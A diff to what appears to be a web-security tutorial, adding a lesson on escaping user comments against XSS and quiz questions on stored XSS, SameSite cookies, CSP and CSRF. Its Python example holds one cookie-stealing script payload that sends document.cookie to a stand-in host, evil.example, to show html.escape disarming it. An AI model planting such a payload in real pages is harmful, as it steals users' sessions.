@@ -76,12 +76,36 @@ but requested an insecure script 'http://cdn.example/lib.js'.
 
 The solution is nearly always one letter: `https://`. With the header `Strict-Transport-Security` (**HSTS**), you also tell the browser never to try your website without HTTPS again.
 
+### Disarm a comment
+A visitor writes a script into your comment field. One function turns it into harmless text:
+
+```run
+import html
+comment = "Nice! <script>fetch('https://evil.example?c=' + document.cookie)</script>"
+print("dangerous:", f"<p>{comment}</p>"[:60], "...")
+print("safe:     ", f"<p>{html.escape(comment)}</p>"[:60], "...")
+```
+
+The browser shows `&lt;` as a `<` on the screen, but never runs it. React does this by itself with everything in curly brackets.
+
 ## Check yourself
 ::: ask Does HttpOnly protect against XSS?
 Only against stealing the cookie. The script still runs, and can do things in the user's name. The cure for XSS is clean output.
 :::
 ::: ask Your API uses no cookies, but a token in the Authorization header. Is CSRF possible?
 Practically not. The browser doesn't send this header by itself, so a foreign page can't do it either.
+:::
+::: ask What's stored XSS?
+The evil script lies in your database, for example in a comment, and runs for everyone who opens the page.
+:::
+::: ask Why does `SameSite=Lax` stop most CSRF?
+The cookie isn't sent along when a foreign page starts a POST. Without it you aren't signed in there.
+:::
+::: ask What does CSP do if an attacker did get a script into the page?
+It allows only scripts from places on the list. The foreign one isn't run. It's the second belt, not a replacement for escaping.
+:::
+::: ask Interview: XSS or CSRF: explain the difference in two sentences.
+With XSS foreign code runs inside your page. With CSRF no foreign code runs there, but another page uses the fact that the browser sends your cookie along.
 :::
 ::: try Write `<b>hello</b>` into the comment field of your own project. What do you see?
 If you see the characters `<b>`, all is well. If you see a **bold** hello, your page takes foreign HTML, and has to be repaired.
